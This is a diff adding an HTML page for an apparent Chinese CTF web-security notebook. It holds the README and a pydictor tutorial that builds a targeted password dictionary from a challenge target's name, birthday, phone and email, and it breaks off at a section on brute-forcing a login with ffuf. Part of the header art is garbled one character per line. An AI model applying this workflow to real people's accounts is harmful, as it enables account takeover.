@@ -1,0 +1,876 @@
+<!doctype html>
+<html lang="zh-CN" data-theme="dark">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Cybersecurity Notebook</title>
+<meta name="description" content="Web 安全靶场笔记：注入、文件、编码、命令执行，附可搜索的在线站点。">
+<meta property="og:title" content="Cybersecurity Notebook">
+<meta property="og:description" content="Web 安全靶场笔记：注入、文件、编码、命令执行，附可搜索的在线站点。">
+<meta name="color-scheme" content="dark light">
+<style>
+:root{
+  --bg:#070b12;--bg2:#0a111c;--panel:#0d1624;--panel2:#111c2e;
+  --text:#e6edf7;--muted:#8fa3bb;--line:rgba(148,163,184,.16);
+  --acc:#5eead4;--acc2:#818cf8;--warn:#fbbf24;--code:#0a1422;
+  --shadow:0 24px 70px rgba(0,0,0,.45);--r:16px;
+}
+[data-theme="light"]{
+  --bg:#f6f8fb;--bg2:#eef2f7;--panel:#ffffff;--panel2:#f1f5f9;
+  --text:#0f172a;--muted:#55657a;--line:rgba(15,23,42,.12);
+  --code:#f1f5f9;--shadow:0 20px 50px rgba(15,23,42,.10);
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth;scroll-padding-top:78px}
+body{margin:0;background:radial-gradient(1100px 520px at 82% -10%,rgba(94,234,212,.13),transparent 60%),var(--bg);color:var(--text);font:15.5px/1.75 "Segoe UI","Microsoft YaHei",system-ui,-apple-system,sans-serif;-webkit-font-smoothing:antialiased}
+a{color:var(--acc);text-decoration:none}
+a:hover{text-decoration:underline}
+code{font-family:"JetBrains Mono",Consolas,"Cascadia Code",monospace;font-size:.92em}
+#bar{position:fixed;top:0;left:0;height:3px;width:0;background:linear-gradient(90deg,var(--acc),var(--acc2));z-index:60}
+.top{position:sticky;top:0;z-index:50;display:flex;align-items:center;gap:14px;padding:10px 22px;backdrop-filter:blur(14px);background:color-mix(in srgb,var(--bg) 78%,transparent);border-bottom:1px solid var(--line)}
+.brand{display:flex;align-items:center;gap:9px;font-weight:700;color:var(--text);letter-spacing:.2px}
+.brand .dot{width:9px;height:9px;border-radius:50%;background:var(--acc);box-shadow:0 0 16px var(--acc)}
+.top .sp{flex:1}
+.search{display:flex;align-items:center;gap:8px;background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:7px 11px;min-width:200px}
+.search input{border:0;outline:0;background:transparent;color:var(--text);width:150px;font-size:13.5px}
+.search kbd{font-size:11px;color:var(--muted);border:1px solid var(--line);border-radius:5px;padding:1px 5px}
+.iconbtn{background:var(--panel);border:1px solid var(--line);color:var(--text);border-radius:10px;padding:7px 11px;cursor:pointer;font-size:14px}
+.iconbtn:hover{border-color:var(--acc)}
+.hero{position:relative;display:grid;grid-template-columns:minmax(0,1.15fr) minmax(0,.85fr);gap:36px;align-items:center;max-width:1180px;margin:0 auto;padding:72px 26px 54px}
+.eyebrow{display:inline-block;font-size:11.5px;letter-spacing:2.4px;color:var(--acc);border:1px solid var(--line);border-radius:999px;padding:5px 12px;background:var(--panel)}
+.hero h1{font-size:clamp(34px,5vw,58px);line-height:1.08;margin:18px 0 14px;letter-spacing:-1px}
+.hero h1 span{background:linear-gradient(120deg,var(--acc),var(--acc2));-webkit-background-clip:text;background-clip:text;color:transparent}
+.lede{color:var(--muted);font-size:16.5px;max-width:58ch;margin:0 0 22px}
+.cta{display:flex;gap:10px;flex-wrap:wrap}
+.btn{display:inline-flex;align-items:center;gap:8px;border-radius:11px;padding:10px 16px;border:1px solid var(--line);color:var(--text);background:var(--panel);font-weight:600;font-size:13.5px}
+.btn.primary{background:linear-gradient(120deg,var(--acc),#2dd4bf);color:#04211d;border:0}
+.btn:hover{text-decoration:none;border-color:var(--acc)}
+.stats{display:flex;gap:26px;margin-top:28px;flex-wrap:wrap}
+.stat b{display:block;font-size:24px;line-height:1.1}
+.stat span{font-size:11.5px;color:var(--muted);letter-spacing:.6px}
+.art{background:linear-gradient(180deg,var(--panel),var(--panel2));border:1px solid var(--line);border-radius:18px;box-shadow:var(--shadow);overflow:hidden}
+.art .bar2{display:flex;gap:6px;padding:11px 13px;border-bottom:1px solid var(--line)}
+.art .bar2 i{width:10px;height:10px;border-radius:50%;background:#2a3a4f;display:block}
+.art .bar2 i:nth-child(1){background:#f87171}.art .bar2 i:nth-child(2){background:#fbbf24}.art .bar2 i:nth-child(3){background:#34d399}
+.art pre{margin:0;padding:18px 18px 20px;font-size:12.2px;line-height:1.65;color:#b7c6da;overflow:auto}
+.art pre .k{color:var(--acc)}.art pre .c{color:#64748b}
+main{display:grid;grid-template-columns:280px minmax(0,1fr);gap:34px;max-width:1180px;margin:0 auto;padding:20px 26px 80px;align-items:start}
+.side{position:sticky;top:76px;max-height:calc(100vh - 96px);overflow:auto;padding-right:6px}
+.side h4{font-size:11px;letter-spacing:1.6px;color:var(--muted);margin:18px 0 6px;text-transform:uppercase}
+.side a{display:block;color:var(--muted);font-size:13.2px;padding:5px 9px;border-radius:8px;border-left:2px solid transparent;line-height:1.45}
+.side a:hover{color:var(--text);background:var(--panel);text-decoration:none}
+.side a.active{color:var(--acc);border-left-color:var(--acc);background:var(--panel)}
+.content{min-width:0}
+section.card{background:linear-gradient(180deg,var(--panel),var(--bg2));border:1px solid var(--line);border-radius:var(--r);padding:30px 34px;margin:0 0 26px;box-shadow:0 10px 30px rgba(0,0,0,.15)}
+section.card>h2{margin:0 0 4px;font-size:23px;letter-spacing:-.3px}
+.src{font-size:11.5px;color:var(--muted);font-family:Consolas,monospace;margin-bottom:16px}
+.content h3{font-size:19px;margin:26px 0 10px}
+.content h4{font-size:16.5px;margin:22px 0 8px}
+.content h5{font-size:15px;margin:18px 0 6px;color:var(--muted)}
+.content p{margin:10px 0}
+.content ul,.content ol{padding-left:22px;margin:10px 0}
+.content li{margin:4px 0}
+.content blockquote{margin:14px 0;padding:10px 16px;border-left:3px solid var(--acc);background:var(--panel2);border-radius:0 10px 10px 0;color:var(--muted)}
+.content hr{border:0;border-top:1px solid var(--line);margin:22px 0}
+.content code{background:var(--code);border:1px solid var(--line);border-radius:5px;padding:1px 6px;color:#c7f5ec}
+.content pre.code{background:var(--code);border:1px solid var(--line);border-radius:12px;padding:16px 18px;overflow:auto;margin:14px 0;position:relative}
+.content pre.code code{background:none;border:0;padding:0;color:#cfe3f5;font-size:12.8px;line-height:1.7}
+.content pre.code[data-lang]:not([data-lang=""])::before{content:attr(data-lang);position:absolute;top:8px;right:12px;font-size:10.5px;color:var(--muted);letter-spacing:.8px}
+.tw{overflow:auto;margin:14px 0}
+table{border-collapse:collapse;width:100%;font-size:13.5px}
+th,td{border:1px solid var(--line);padding:8px 11px;text-align:left;vertical-align:top}
+th{background:var(--panel2);font-weight:600}
+tbody tr:nth-child(even){background:color-mix(in srgb,var(--panel2) 55%,transparent)}
+.hit{outline:2px solid var(--acc);outline-offset:6px;border-radius:var(--r)}
+.empty{color:var(--muted);text-align:center;padding:40px}
+footer{max-width:1180px;margin:0 auto;padding:26px;border-top:1px solid var(--line);color:var(--muted);font-size:12.5px;display:flex;gap:16px;flex-wrap:wrap}
+footer .sp{flex:1}
+@media (max-width:960px){
+  .hero{grid-template-columns:1fr;padding-top:46px}.art{order:-1}
+  main{grid-template-columns:1fr;padding:10px 16px 60px}
+  .side{position:fixed;inset:56px auto 0 0;width:min(82vw,320px);background:var(--bg);border-right:1px solid var(--line);padding:12px 14px;transform:translateX(-105%);transition:.25s;z-index:45;max-height:none}
+  .side.open{transform:none;box-shadow:var(--shadow)}
+  #menu{display:inline-flex}
+  section.card{padding:22px 18px}
+}
+@media print{.top,.side,.cta,#bar{display:none}main{display:block}section.card{break-inside:avoid;box-shadow:none}}
+</style>
+</head>
+<body>
+<div id="bar"></div>
+<header class="top">
+  <a class="brand" href="#top"><span class="dot"></span>Cyber Notebook</a>
+  <span class="sp"></span>
+  <span class="search"><input id="q" placeholder="搜索内容…" aria-label="搜索"><kbd>Ctrl K</kbd></span>
+  <span id="hits" style="font-size:12px;color:var(--muted)"></span>
+  <button class="iconbtn" id="menu" title="目录" style="display:none">☰</button>
+  <button class="iconbtn" id="theme" title="切换主题">◐</button>
+  <a class="iconbtn" href="https://github.com/Mistweir/Cybersecurity-Notebook" title="GitHub">GitHub</a>
+</header>
+<a id="top"></a>
+<section class="hero">
+  <div>
+    <span class="eyebrow">CTF WRITEUPS · WEB SECURITY</span>
+    <h1>Cybersecurity<br>Notebook</h1>
+    <p class="lede">把靶场里的每一次绕过、每一条 payload、每一个踩过的坑，整理成能检索、能复现、能讲给别人听的笔记。</p>
+    <div class="cta">
+      <a class="btn primary" href="#s1">开始阅读</a>
+      <a class="btn" href="https://github.com/Mistweir/Cybersecurity-Notebook">源码 / Star</a>
+      <a class="btn" href="https://github.com/Mistweir/Cybersecurity-Notebook/blob/main/README.md">README</a>
+    </div>
+    <div class="stats"><div class="stat"><b>20+</b><span>篇笔记</span></div><div class="stat"><b>4</b><span>个方向</span></div><div class="stat"><b>0</b><span>外部依赖</span></div></div>
+  </div>
+  <div class="art">
+    <div class="bar2"><i></i><i></i><i></i></div>
+    <pre><
+s
+p
+a
+n
+ 
+c
+l
+a
+s
+s
+=
+"
+c
+"
+>
+/
+/
+ 
+学
+习
+路
+径
+<
+/
+s
+p
+a
+n
+>
+
+
+
+
+ 
+ 
+<
+s
+p
+a
+n
+ 
+c
+l
+a
+s
+s
+=
+"
+k
+"
+>
+0
+1
+ 
+注
+入
+<
+/
+s
+p
+a
+n
+>
+ 
+ 
+ 
+联
+合
+查
+询
+ 
+·
+ 
+报
+错
+ 
+·
+ 
+类
+型
+判
+断
+
+
+ 
+ 
+<
+s
+p
+a
+n
+ 
+c
+l
+a
+s
+s
+=
+"
+k
+"
+>
+0
+2
+ 
+文
+件
+<
+/
+s
+p
+a
+n
+>
+ 
+ 
+ 
+伪
+协
+议
+ 
+·
+ 
+包
+含
+ 
+·
+ 
+穿
+越
+
+
+ 
+ 
+<
+s
+p
+a
+n
+ 
+c
+l
+a
+s
+s
+=
+"
+k
+"
+>
+0
+3
+ 
+编
+码
+<
+/
+s
+p
+a
+n
+>
+ 
+ 
+ 
+U
+n
+i
+c
+o
+d
+e
+ 
+·
+ 
+U
+R
+L
+ 
+·
+ 
+R
+O
+T
+1
+3
+
+
+ 
+ 
+<
+s
+p
+a
+n
+ 
+c
+l
+a
+s
+s
+=
+"
+k
+"
+>
+0
+4
+ 
+命
+令
+<
+/
+s
+p
+a
+n
+>
+ 
+ 
+ 
+管
+道
+符
+ 
+·
+ 
+参
+数
+拼
+接
+
+
+
+
+ 
+ 
+<
+s
+p
+a
+n
+ 
+c
+l
+a
+s
+s
+=
+"
+c
+"
+>
+p
+a
+y
+l
+o
+a
+d
+<
+/
+s
+p
+a
+n
+>
+ 
+→
+ 
+<
+s
+p
+a
+n
+ 
+c
+l
+a
+s
+s
+=
+"
+c
+"
+>
+复
+现
+<
+/
+s
+p
+a
+n
+>
+ 
+→
+ 
+<
+s
+p
+a
+n
+ 
+c
+l
+a
+s
+s
+=
+"
+k
+"
+>
+笔
+记
+<
+/
+s
+p
+a
+n
+></pre>
+  </div>
+</section>
+<main>
+  <aside class="side"><h4>总览</h4><a href="#s1">Cybersecurity Notebook</a><h4>工具箱</h4><a href="#s2">工具</a><a href="#s3">pydictor-社工密码爆破</a><a href="#s4">pydictor 字典生成</a><h4>靶场记录</h4><a href="#s5">靶场记录</a><a href="#s6">注入</a><a href="#s7">文件相关</a><a href="#s8">编码与字符集</a><a href="#s9">命令执行</a><a href="#s10">SQL 注入</a><a href="#s11">SQL注入 - 注入类型判断与选择</a><a href="#s12">[sqli-labs Less-1~3] 联合查询注入</a><a href="#s13">[sqli-labs Less-5~6] updatexml 报错注入</a><a href="#s14">[强网杯 2019] 随便注</a><a href="#s15">[极客大挑战 2019]EasySQL（编码问题）</a><a href="#s16">[极客大挑战 2019]LoveSQL</a><a href="#s17">[ACTF2020 新生赛]Include（PHP伪协议）</a><a href="#s18">[HCTF 2018]WarmUp</a><a href="#s19">Unicode数字与单字符绕过</a><a href="#s20">二维码（foremost与ARCHRP的使用）</a><a href="#s21">回旋踢（ROT13凯撒密码）</a><a href="#s22">POST 传参与 URL 编码</a><a href="#s23">POST 文件上传 / 表单参数执行</a><a href="#s24">Ping Ping Ping - 管道符命令注入</a></aside>
+  <div class="content">
+    <section class="card" id="s1" data-text="cybersecurity notebook ! pages https://github.com/mistweir/cybersecurity-notebook/actions/workflows/pages.yml/badge.svg https://mistweir.github.io/cybersecurity-notebook/ ! license: mit https://img.shields.io/badge/license-mit-2dd4bf license ! notes https://img.shields.io/badge/notes-20-818cf8 靶场记录/ 一个 web 安全学习者的实战笔记本：把靶场里的每一次绕过、每一条 payload、每一个踩过的坑， 整理成 能检索、能复现、能讲给别人听 的笔记。 在线站点： （全文搜索 · 目录导航 · 深浅色 · 手机可读） 这是什么 这不是“题解合集”，而是一份按 攻击面 组织的学习地图： - 靶场记录 ：按注入、文件、命令执行、编码等方向归档，每篇尽量写清“为什么这样试”； - 工具 ：字典生成、编码转换等常用工具的最小可用笔记； - 每篇笔记保留 原始 payload / 请求 / 回显 ，方便复现时对照。 所有内容仅用于 授权环境 的学习与防御研究。请勿对未授权系统使用其中的技术。 目录 方向 内容 入口 --- --- --- web · 注入 联合查询、报错注入、类型判断、waf/编码绕过 靶场记录/01 web/01 注入 靶场记录/01 web/01 注入/ web · 文件 文件包含（php 伪协议）、路径穿越 靶场记录/01 web/02 文件相关 靶场记录/01 web/02 文件相关/ web · 编码 unicode、url 编码、二维码、rot13 靶场记录/01 web/03 编码与字符集 靶场记录/01 web/03 编码与字符集/ web · 命令执行 管道符注入、参数注入 靶场记录/01 web/04 命令执行 靶场记录/01 web/04 命令执行/ 工具箱 字典生成、社工密码、编码处理 工具 工具/ 精选笔记 - sql 注入：类型判断与选择 靶场记录/01 web/01 注入/sql注入-注入类型判断与选择.md - sqli-labs less-1~3：联合查询注入 靶场记录/01 web/01 注入/%5bsqli-labs%20less-1~3%5d联合查询注入.md - sqli-labs less-5~6：updatexml 报错注入 靶场记录/01 web/01 注入/%5bsqli-labs%20less-5~6%5dupdatexml报错注入.md - php 伪协议与文件包含 靶场记录/01 web/02 文件相关/%5bactf2020%20新生赛%5dinclude（php伪协议）.md - 路径穿越：hctf 2018 warmup 靶场记录/01 web/02 文件相关/%5bhctf%202018%5dwarmup（路径穿越）.md - ping ping ping：管道符命令注入 靶场记录/01 web/04 命令执行/ping%20ping%20ping-管道符命令注入.md 怎么读 在线 ：打开 ，用顶部搜索框直接搜 payload、函数名或题目名。 本地 ： site/build.py 只用 python 标准库，把全部笔记渲染成一个可搜索的单文件站点。 约定 - 每篇笔记尽量包含： 环境 / 目标 / 思路 / 关键 payload / 结果 / 修复视角 ； - 题目名保留原始来源，flag 与真实凭据一律不落库； - 笔记是学习记录，不保证覆盖所有解法；欢迎 issue 指正。 许可 本仓库内容以 mit 许可证 license 发布。题目名称、题面与靶场环境归各自平台/作者所有， 本仓库只保留个人解题过程与学习记录。"><h2>Cybersecurity Notebook</h2><div class="src">README.md</div><h3>Cybersecurity Notebook</h3>
+<p><a href="https://mistweir.github.io/Cybersecurity-Notebook/"><img src="https://github.com/Mistweir/Cybersecurity-Notebook/actions/workflows/pages.yml/badge.svg" alt="pages" loading="lazy"></a> <a href="LICENSE"><img src="https://img.shields.io/badge/license-MIT-2dd4bf" alt="license: MIT" loading="lazy"></a> <a href="靶场记录/"><img src="https://img.shields.io/badge/notes-20-818cf8" alt="notes" loading="lazy"></a></p>
+<blockquote><p>一个 Web 安全学习者的实战笔记本：把靶场里的每一次绕过、每一条 payload、每一个踩过的坑， 整理成<strong>能检索、能复现、能讲给别人听</strong>的笔记。</p></blockquote>
+<p>在线站点：<strong>&lt;https://mistweir.github.io/Cybersecurity-Notebook/&gt;</strong> （全文搜索 · 目录导航 · 深浅色 · 手机可读）</p>
+<h4>这是什么</h4>
+<p>这不是“题解合集”，而是一份按<strong>攻击面</strong>组织的学习地图：</p>
+<ul><li><strong>靶场记录</strong>：按注入、文件、命令执行、编码等方向归档，每篇尽量写清“为什么这样试”；</li><li><strong>工具</strong>：字典生成、编码转换等常用工具的最小可用笔记；</li><li>每篇笔记保留<strong>原始 payload / 请求 / 回显</strong>，方便复现时对照。</li></ul>
+<blockquote><p>所有内容仅用于<strong>授权环境</strong>的学习与防御研究。请勿对未授权系统使用其中的技术。</p></blockquote>
+<h4>目录</h4>
+<div class="tw"><table><thead><tr><th>方向</th><th>内容</th><th>入口</th></tr></thead><tbody><tr><td>Web · 注入</td><td>联合查询、报错注入、类型判断、WAF/编码绕过</td><td><a href="靶场记录/01_Web/01_注入/"><code>靶场记录/01_Web/01_注入</code></a></td></tr><tr><td>Web · 文件</td><td>文件包含（PHP 伪协议）、路径穿越</td><td><a href="靶场记录/01_Web/02_文件相关/"><code>靶场记录/01_Web/02_文件相关</code></a></td></tr><tr><td>Web · 编码</td><td>Unicode、URL 编码、二维码、ROT13</td><td><a href="靶场记录/01_Web/03_编码与字符集/"><code>靶场记录/01_Web/03_编码与字符集</code></a></td></tr><tr><td>Web · 命令执行</td><td>管道符注入、参数注入</td><td><a href="靶场记录/01_Web/04_命令执行/"><code>靶场记录/01_Web/04_命令执行</code></a></td></tr><tr><td>工具箱</td><td>字典生成、社工密码、编码处理</td><td><a href="工具/"><code>工具</code></a></td></tr></tbody></table></div>
+<h4>精选笔记</h4>
+<ul><li><a href="靶场记录/01_Web/01_注入/SQL注入-注入类型判断与选择.md">SQL 注入：类型判断与选择</a></li><li><a href="靶场记录/01_Web/01_注入/%5Bsqli-labs%20Less-1~3%5D联合查询注入.md">sqli-labs Less-1~3：联合查询注入</a></li><li><a href="靶场记录/01_Web/01_注入/%5Bsqli-labs%20Less-5~6%5Dupdatexml报错注入.md">sqli-labs Less-5~6：updatexml 报错注入</a></li><li><a href="靶场记录/01_Web/02_文件相关/%5BACTF2020%20新生赛%5DInclude（PHP伪协议）.md">PHP 伪协议与文件包含</a></li><li><a href="靶场记录/01_Web/02_文件相关/%5BHCTF%202018%5DWarmUp（路径穿越）.md">路径穿越：HCTF 2018 WarmUp</a></li><li><a href="靶场记录/01_Web/04_命令执行/Ping%20Ping%20Ping-管道符命令注入.md">Ping Ping Ping：管道符命令注入</a></li></ul>
+<h4>怎么读</h4>
+<p><strong>在线</strong>：打开 &lt;https://mistweir.github.io/Cybersecurity-Notebook/&gt;，用顶部搜索框直接搜 payload、函数名或题目名。</p>
+<p><strong>本地</strong>：</p>
+<pre class="code" data-lang="bash"><code>git clone https://github.com/Mistweir/Cybersecurity-Notebook.git
+cd Cybersecurity-Notebook
+# 任意 Markdown 阅读器打开；或本地预览站点：
+python site/build.py
+# 打开 site/index.html</code></pre>
+<p><code>site/build.py</code> 只用 Python 标准库，把全部笔记渲染成一个可搜索的单文件站点。</p>
+<h4>约定</h4>
+<ul><li>每篇笔记尽量包含：<strong>环境 / 目标 / 思路 / 关键 payload / 结果 / 修复视角</strong>；</li><li>题目名保留原始来源，flag 与真实凭据一律不落库；</li><li>笔记是学习记录，不保证覆盖所有解法；欢迎 issue 指正。</li></ul>
+<h4>许可</h4>
+<p>本仓库内容以 <a href="LICENSE">MIT 许可证</a> 发布。题目名称、题面与靶场环境归各自平台/作者所有， 本仓库只保留个人解题过程与学习记录。</p></section><section class="card" id="s2" data-text="工具 常用工具的最小可用笔记：安装、核心参数、一个真实例子、容易踩的坑。 笔记 内容 --- --- pydictor：社工密码爆破 pydictor-社工密码爆破.md 按目标信息生成候选字典，配合授权测试使用 pydictor：生日与数字字典 pydictor-生日与数字字典生成.md 数字/生日规则生成与去重 工具只用于自有或获授权的环境。生成字典前先确认授权范围。"><h2>工具</h2><div class="src">工具/README.md</div><h3>工具</h3>
+<p>常用工具的最小可用笔记：安装、核心参数、一个真实例子、容易踩的坑。</p>
+<div class="tw"><table><thead><tr><th>笔记</th><th>内容</th></tr></thead><tbody><tr><td><a href="pydictor-社工密码爆破.md">pydictor：社工密码爆破</a></td><td>按目标信息生成候选字典，配合授权测试使用</td></tr><tr><td><a href="pydictor-生日与数字字典生成.md">pydictor：生日与数字字典</a></td><td>数字/生日规则生成与去重</td></tr></tbody></table></div>
+<blockquote><p>工具只用于自有或获授权的环境。生成字典前先确认授权范围。</p></blockquote></section><section class="card" id="s3" data-text="下面按“准备 → 填字段 → 生成 → 用字典爆破”的顺序说明，最后给出针对这道题可以直接复制的命令。 1. 准备 pydictor pydictor 是 python 脚本，需要 python 3： windows 下把 python3 换成 python 即可。 2. 进入 sedb 交互界面 进入后提示符是： 常用命令： 命令 作用 --- --- help 查看帮助 set 字段 值 设置信息，可一次给多个值 show 查看已设置的信息 rm 字段 删除某个字段 level 1~5 变体级别， 数字越小变体越多 ，1 最全 leet 0/1 是否开启 1337 变体（0 关闭） len 最小 最大 限制生成密码长度 head 前缀 / tail 后缀 全局加前缀/后缀 output 目录 指定结果目录 run 开始生成 exit / quit 退出 3. sedb 支持的个人信息字段 字段 含义 本题的值 --- --- --- cname 中文姓名，或姓名全拼 向问天 或 xiangwentian ename 英文名/姓名全拼 xiangwentian sname 姓名简拼（首字母） xwt birth 生日，必须是 8 位数字 20030321 phone 手机号，11 位 13560833734 email 邮箱 8347898324@qq.com nickname 昵称 tian usedpwd 历史密码（可选） 题目没给可不填 usedchar 常用字符（可选） 可不填 otherdate 其他日期（可选） 可填 20030321 idcard 身份证号（可选） 可不填 jobnum 工号（可选） 可不填 postcode 邮编（可选） 可不填 uphone / hphone 单位/家庭电话（可选） 可不填 set 会做格式校验： birth 必须是 8 位数字， phone 必须是 11 位数字， email 要符合邮箱格式。填错时不会写入。 同一个字段可以给多个值，例如： 4. 针对本题的生成命令 方式 a：交互式输入 show 用来确认字段都设置成功； run 开始生成。 方式 b：非交互式（推荐，方便重复） linux / macos： windows powershell： 或者先把命令写进 sedb cmds.txt ，再执行： 5. 输出位置和结果 run 结束后会打印类似： 默认输出在 results/sedb .txt ，编码一般是 utf-8。 这份 7832 行的字典就是用本题信息、默认配置生成的完整结果，里面同时包含： 这也是为什么两个不同实例会命中不同密码：字典是同一份，取的是不同行。 6. 想要“更完整”的字典怎么办 run 生成的“完整”是相对于 你填的字段 + level + leet 而言的，不是无限组合。想更全可以： 说明： - level 1 ：变体最多（大小写、重复、反转、首字母等全开）； level 5 只保留原始值。 - leet 1 ：额外生成 1337 变体，字典会明显变大。 - 多填 usedpwd 、 usedchar 、 otherdate 等字段，规则会继续扩展。 - 字段越多、level 越低、leet 打开，字典可能从几千行涨到几十万甚至上百万行，爆破时间也会变长。 如果字典太大，可以用 len 6 16 限制长度，或提高 level 减少变体。 7. 用生成的字典爆破 用 ffuf -fr 会过滤掉所有包含“用户名或密码错误”的响应，剩下的就是命中项。 用 python 脚本 题目量级只有几千条，单线程也很快；如果字典到几十万条，再加线程池。 8. 常见问题 1. set birth 没反应 生日必须是 8 位纯数字， 2003-03-21 、 030321 这种格式不行，要写 20030321 。 2. set phone 没反应 手机号必须是 11 位数字。 3. run 报错或没生成文件 先 show 确认至少设置了一个字段； results/ 目录要有写权限。 4. 中文姓名怎么填 cname 可以填中文 向问天 ，也可以填拼音 xiangwentian 。如果控制台编码有问题，建议先用拼音；需要中文组合时再单独用 utf-8 环境生成。 5. 字典跑完没命中 先确认用户名是不是 admin ，再尝试： - 补 usedpwd 、 usedchar 、 otherdate - 打开 leet 1 - 把 sname 换成 xiangwt 、 xwentian 等不同简拼写法 - 确认目标页面的错误提示文字，过滤器不要写错 核心思路就是： 信息越全，字典越贴近目标；pydictor 负责把“人可能怎么组合”穷举出来，你负责把结果喂给登录接口。"><h2>pydictor-社工密码爆破</h2><div class="src">工具/pydictor-社工密码爆破.md</div><p>下面按“准备 → 填字段 → 生成 → 用字典爆破”的顺序说明，最后给出针对这道题可以直接复制的命令。</p>
+<h4>1. 准备 pydictor</h4>
+<p>pydictor 是 Python 脚本，需要 Python 3：</p>
+<pre class="code" data-lang="bash"><code>git clone https://github.com/LandGrey/pydictor.git
+cd pydictor
+python3 pydictor.py --help</code></pre>
+<p>Windows 下把 <code>python3</code> 换成 <code>python</code> 即可。</p>
+<h4>2. 进入 SEDB 交互界面</h4>
+<pre class="code" data-lang="bash"><code>python3 pydictor.py --sedb</code></pre>
+<p>进入后提示符是：</p>
+<pre class="code" data-lang="text"><code>pydictor SEDB&gt;&gt;</code></pre>
+<p>常用命令：</p>
+<div class="tw"><table><thead><tr><th>命令</th><th>作用</th></tr></thead><tbody><tr><td><code>help</code></td><td>查看帮助</td></tr><tr><td><code>set 字段 值</code></td><td>设置信息，可一次给多个值</td></tr><tr><td><code>show</code></td><td>查看已设置的信息</td></tr><tr><td><code>rm 字段</code></td><td>删除某个字段</td></tr><tr><td><code>level 1~5</code></td><td>变体级别，<strong>数字越小变体越多</strong>，1 最全</td></tr><tr><td><code>leet 0/1</code></td><td>是否开启 1337 变体（0 关闭）</td></tr><tr><td><code>len 最小 最大</code></td><td>限制生成密码长度</td></tr><tr><td><code>head 前缀</code> / <code>tail 后缀</code></td><td>全局加前缀/后缀</td></tr><tr><td><code>output 目录</code></td><td>指定结果目录</td></tr><tr><td><code>run</code></td><td>开始生成</td></tr><tr><td><code>exit</code> / <code>quit</code></td><td>退出</td></tr></tbody></table></div>
+<h4>3. SEDB 支持的个人信息字段</h4>
+<div class="tw"><table><thead><tr><th>字段</th><th>含义</th><th>本题的值</th></tr></thead><tbody><tr><td><code>cname</code></td><td>中文姓名，或姓名全拼</td><td><code>向问天</code> 或 <code>xiangwentian</code></td></tr><tr><td><code>ename</code></td><td>英文名/姓名全拼</td><td><code>xiangwentian</code></td></tr><tr><td><code>sname</code></td><td>姓名简拼（首字母）</td><td><code>xwt</code></td></tr><tr><td><code>birth</code></td><td>生日，必须是 8 位数字</td><td><code>20030321</code></td></tr><tr><td><code>phone</code></td><td>手机号，11 位</td><td><code>13560833734</code></td></tr><tr><td><code>email</code></td><td>邮箱</td><td><code>8347898324@qq.com</code></td></tr><tr><td><code>nickname</code></td><td>昵称</td><td><code>tian</code></td></tr><tr><td><code>usedpwd</code></td><td>历史密码（可选）</td><td>题目没给可不填</td></tr><tr><td><code>usedchar</code></td><td>常用字符（可选）</td><td>可不填</td></tr><tr><td><code>otherdate</code></td><td>其他日期（可选）</td><td>可填 <code>20030321</code></td></tr><tr><td><code>idcard</code></td><td>身份证号（可选）</td><td>可不填</td></tr><tr><td><code>jobnum</code></td><td>工号（可选）</td><td>可不填</td></tr><tr><td><code>postcode</code></td><td>邮编（可选）</td><td>可不填</td></tr><tr><td><code>uphone</code> / <code>hphone</code></td><td>单位/家庭电话（可选）</td><td>可不填</td></tr></tbody></table></div>
+<blockquote><p><code>set</code> 会做格式校验：<code>birth</code> 必须是 8 位数字，<code>phone</code> 必须是 11 位数字，<code>email</code> 要符合邮箱格式。填错时不会写入。</p>
+<p>同一个字段可以给多个值，例如：</p>
+<pre class="code" data-lang="text"><code>set sname xwt XWT
+set birth 20030321 030321</code></pre></blockquote>
+<h4>4. 针对本题的生成命令</h4>
+<h5>方式 A：交互式输入</h5>
+<pre class="code" data-lang="text"><code>set cname xiangwentian
+set ename xiangwentian
+set sname xwt
+set birth 20030321
+set phone 13560833734
+set email 8347898324@qq.com
+set nickname tian
+show
+run
+exit</code></pre>
+<p><code>show</code> 用来确认字段都设置成功；<code>run</code> 开始生成。</p>
+<h5>方式 B：非交互式（推荐，方便重复）</h5>
+<p>Linux / macOS：</p>
+<pre class="code" data-lang="bash"><code>python3 pydictor.py --sedb &lt;&lt;'EOF'
+set cname xiangwentian
+set ename xiangwentian
+set sname xwt
+set birth 20030321
+set phone 13560833734
+set email 8347898324@qq.com
+set nickname tian
+run
+exit
+EOF</code></pre>
+<p>Windows PowerShell：</p>
+<pre class="code" data-lang="powershell"><code>@'
+set cname xiangwentian
+set ename xiangwentian
+set sname xwt
+set birth 20030321
+set phone 13560833734
+set email 8347898324@qq.com
+set nickname tian
+run
+exit
+'@ | python pydictor.py --sedb</code></pre>
+<p>或者先把命令写进 <code>sedb_cmds.txt</code>，再执行：</p>
+<pre class="code" data-lang="powershell"><code>Get-Content .\sedb_cmds.txt | python .\pydictor.py --sedb</code></pre>
+<h4>5. 输出位置和结果</h4>
+<p><code>run</code> 结束后会打印类似：</p>
+<pre class="code" data-lang="text"><code>[+] A total of : 7832 lines
+[+] Store in   : .../pydictor/results/sedb_093532.txt</code></pre>
+<p>默认输出在 <code>results/sedb_&lt;时分秒&gt;.txt</code>，编码一般是 UTF-8。   这份 7832 行的字典就是用本题信息、默认配置生成的完整结果，里面同时包含：</p>
+<pre class="code" data-lang="text"><code>tian1
+qq.com2003.</code></pre>
+<p>这也是为什么两个不同实例会命中不同密码：字典是同一份，取的是不同行。</p>
+<h4>6. 想要“更完整”的字典怎么办</h4>
+<p><code>run</code> 生成的“完整”是相对于<strong>你填的字段 + level + leet</strong> 而言的，不是无限组合。想更全可以：</p>
+<pre class="code" data-lang="text"><code>level 1
+leet 1
+set usedpwd 旧密码
+set usedchar 常用字符
+set otherdate 20030321
+set idcard ...
+run</code></pre>
+<p>说明：</p>
+<ul><li><strong><code>level 1</code></strong>：变体最多（大小写、重复、反转、首字母等全开）；<code>level 5</code> 只保留原始值。</li><li><strong><code>leet 1</code></strong>：额外生成 1337 变体，字典会明显变大。</li><li>多填 <code>usedpwd</code>、<code>usedchar</code>、<code>otherdate</code> 等字段，规则会继续扩展。</li><li>字段越多、level 越低、leet 打开，字典可能从几千行涨到几十万甚至上百万行，爆破时间也会变长。</li></ul>
+<p>如果字典太大，可以用 <code>len 6 16</code> 限制长度，或提高 level 减少变体。</p>
+<h4>7. 用生成的字典爆破</h4>
+<h5>用 ffuf</h5>
